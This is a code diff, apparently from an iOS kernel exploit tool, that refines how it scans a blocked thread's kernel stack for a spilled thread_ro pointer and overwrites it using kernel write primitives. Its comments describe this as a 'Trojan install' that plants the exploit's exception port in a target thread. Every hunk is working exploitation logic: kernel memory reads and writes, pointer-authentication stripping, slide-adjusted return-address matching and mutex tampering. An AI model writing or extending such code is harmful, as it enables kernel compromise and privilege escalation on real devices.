@@ -380,28 +380,92 @@ static uint64_t TerminusRCStackSavedState(uint64_t thread)
     return unp;
 }
 
-static uint64_t TerminusRCFindSpilledTro(uint64_t kstack)
+static BOOL TerminusRCLooksLikeLr(uint64_t v, uint64_t wantLr)
+{
+    if (!v) return NO;
+    if (v == wantLr) return YES;
+    return TerminusRCUnpac(v) == wantLr;
+}
+
+// Find the saved x27 (the dummy thread_ro fetched by
+// thread_set_exception_ports_internal before it blocked on the mutex) on the
+// call thread's kernel stack.  The first pass walks the frame pointer chain
+// from the saved kernel state; the second pass (deep, once) scans the stack
+// for lck_mtx_lock_slow's saved return address or for the dummy thread_ro and
+// cross-checks each hit against the other value.
+static uint64_t TerminusRCFindSpilledTro(uint64_t kstack, uint64_t dummyTro, BOOL deep)
 {
     uint64_t fp = TerminusRCRead64(kstack + 0x50);
     uint64_t sp = TerminusRCRead64(kstack + 0x60);
+    uint64_t savedLr = TerminusRCRead64(kstack + 0x58);
     uint64_t slide = gSystemInfo.kernelConstant.slide;
     uint64_t wantLr = TRC_LR_AFTER_MTX_LOCK + slide;
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc install fp=0x%llx sp=0x%llx wantLr=0x%llx", fp, sp, wantLr]);
-    for (int i = 0; i < 24; i++) {
-        if (!TerminusRCPtrOK(fp) || fp <= sp || fp >= kstack) break;
+        @"APP rc install fp=0x%llx lr=0x%llx sp=0x%llx wantLr=0x%llx",
+        fp, savedLr, sp, wantLr]);
+    for (int i = 0; i < 32; i++) {
+        if (!TerminusRCPtrOK(fp) || fp <= sp || fp >= kstack) {
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc walk stop i=%d fp=0x%llx ok=%d sp=0x%llx ks=0x%llx",
+                i, fp, TerminusRCPtrOK(fp), sp, kstack]);
+            break;
+        }
         uint64_t rawLr = TerminusRCRead64(fp + 8);
         uint64_t lr = TerminusRCPtrOK(rawLr) ? rawLr : TerminusRCUnpac(rawLr);
-        uint64_t prev = TerminusRCRead64(fp);
-        prev = TerminusRCPtrOK(prev) ? prev : TerminusRCUnpac(prev);
-        if (lr == wantLr) {
+        uint64_t prevRaw = TerminusRCRead64(fp);
+        uint64_t prev = TerminusRCPtrOK(prevRaw) ? prevRaw : TerminusRCUnpac(prevRaw);
+        if (i < 8) {
             TerminusProgress([NSString stringWithFormat:
-                @"APP rc install frame=%d fp=0x%llx slot=0x%llx", i, fp,
+                @"APP rc walk i=%d fp=0x%llx raw=0x%llx lr=0x%llx prev=0x%llx",
+                i, fp, rawLr, lr, prev]);
+        }
+        if (TerminusRCLooksLikeLr(rawLr, wantLr)) {
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc walk frame=%d fp=0x%llx slot=0x%llx", i, fp,
                 fp + TRC_MTX_X27_SPILL_FROM_FP]);
             return fp + TRC_MTX_X27_SPILL_FROM_FP;
         }
+        if (prev == fp) break;
         fp = prev;
     }
+    if (!deep || !TerminusRCPtrOK(sp) || sp >= kstack) return 0;
+
+    uint64_t lo = sp & ~0xFULL;
+    uint64_t hi = kstack & ~0xFULL;
+    uint64_t scan = 0, lrHits = 0, troHits = 0;
+    for (uint64_t w = lo; w < hi; w += 16) {
+        uint64_t buf[2] = {0, 0};
+        scan++;
+        if (!TerminusRCRead(w, buf, 16)) {
+            TerminusProgress([NSString stringWithFormat:@"APP rc scan read fail 0x%llx", w]);
+            break;
+        }
+        for (int j = 0; j < 2; j++) {
+            uint64_t v = buf[j];
+            uint64_t a = w + (uint64_t)j * 8;
+            if (TerminusRCLooksLikeLr(v, wantLr)) {
+                lrHits++;
+                uint64_t slot = a - 0x50;
+                uint64_t val = slot ? TerminusRCRead64(slot) : 0;
+                TerminusProgress([NSString stringWithFormat:
+                    @"APP rc scan lr hit at=0x%llx slot=0x%llx val=0x%llx", a, slot, val]);
+                if (val == dummyTro) return slot;
+            }
+            if (v == dummyTro) {
+                troHits++;
+                uint64_t fpCand = a + 0x48;
+                uint64_t lrRawCand = TerminusRCRead64(fpCand + 8);
+                BOOL match = fpCand > sp && fpCand < kstack &&
+                    TerminusRCLooksLikeLr(lrRawCand, wantLr);
+                TerminusProgress([NSString stringWithFormat:
+                    @"APP rc scan tro hit at=0x%llx fp=0x%llx lr=0x%llx match=%d",
+                    a, fpCand, lrRawCand, match]);
+                if (match) return a;
+            }
+        }
+    }
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc scan done windows=%llu lrHits=%llu troHits=%llu", scan, lrHits, troHits]);
     return 0;
 }
 
@@ -414,19 +478,17 @@ static BOOL TerminusRCPatchSlot(uint64_t slot, uint64_t dummyTro, uint64_t targe
         TerminusProgress([NSString stringWithFormat:@"APP rc install canary r=%d", c]);
         return NO;
     }
+    int r;
     if (targetTro > dummyTro) {
-        int r = krw_kmax64(slot, targetTro);
-        TerminusProgress([NSString stringWithFormat:@"APP rc install max r=%d", r]);
-        return r == 0;
+        r = krw_kmax64(slot, targetTro);
+    } else {
+        r = krw_kwrite64_exact(slot, targetTro);
     }
-    int r = krw_kwrite64_exact(slot, targetTro);
-    if (r != 0) {
-        int rr = krw_kmax64(slot, dummyTro);
-        TerminusProgress([NSString stringWithFormat:@"APP rc install exact r=%d restore=%d", r, rr]);
-        return NO;
-    }
-    TerminusProgress(@"APP rc install exact ok");
-    return YES;
+    uint64_t back = TerminusRCRead64(slot);
+    BOOL ok = (r == 0) && (back == targetTro);
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc install patch r=%d back=0x%llx ok=%d", r, back, ok]);
+    return ok;
 }
 
 // Trojan install: the kernel writes our exception port into the target
@@ -527,12 +589,19 @@ static BOOL TerminusRCInstallActions(uint64_t targetThread, uint64_t targetTro, 
 
     uint64_t kstack = 0, slot = 0;
     BOOL needle = NO;
+    BOOL deepDone = NO;
     for (int i = 0; i < 10 && !needle; i++) {
         if (i) usleep(200000);
         uint64_t ks = TerminusRCStackSavedState(callThread);
-        if (!ks) continue;
+        if (!ks) {
+            TerminusProgress([NSString stringWithFormat:@"APP rc install iter=%d no kstack", i]);
+            continue;
+        }
         kstack = ks;
-        if (!slot) slot = TerminusRCFindSpilledTro(ks);
+        if (!slot) {
+            slot = TerminusRCFindSpilledTro(ks, dummyTro, !deepDone);
+            deepDone = YES;
+        }
         uint64_t reg = TerminusRCRead64(ks + 0x40);
         uint64_t spilled = slot ? TerminusRCRead64(slot) : 0;
         TerminusProgress([NSString stringWithFormat:
@@ -540,9 +609,15 @@ static BOOL TerminusRCInstallActions(uint64_t targetThread, uint64_t targetTro, 
             i, ks, reg, slot, spilled]);
         if (spilled == dummyTro) needle = YES;
         else if (reg == dummyTro) { slot = ks + 0x40; needle = YES; }
+        else slot = 0;
     }
     BOOL patched = needle ? TerminusRCPatchSlot(slot, dummyTro, targetTro) : NO;
     TerminusProgress([NSString stringWithFormat:@"APP rc install patched=%d", patched]);
+    if (!patched) {
+        gTerminusRCUnsafe = 1;
+        TerminusProgress(@"APP rc install abort: spill not found, call thread stays blocked");
+        return NO;
+    }
 
     uint64_t relQword = TerminusRCRead64(dummyThread + TRC_THREAD_MUTEX_DATA_OFF);
     relQword = (relQword & 0xffffffff00000000ULL) | TRC_LOCK_RELEASE;
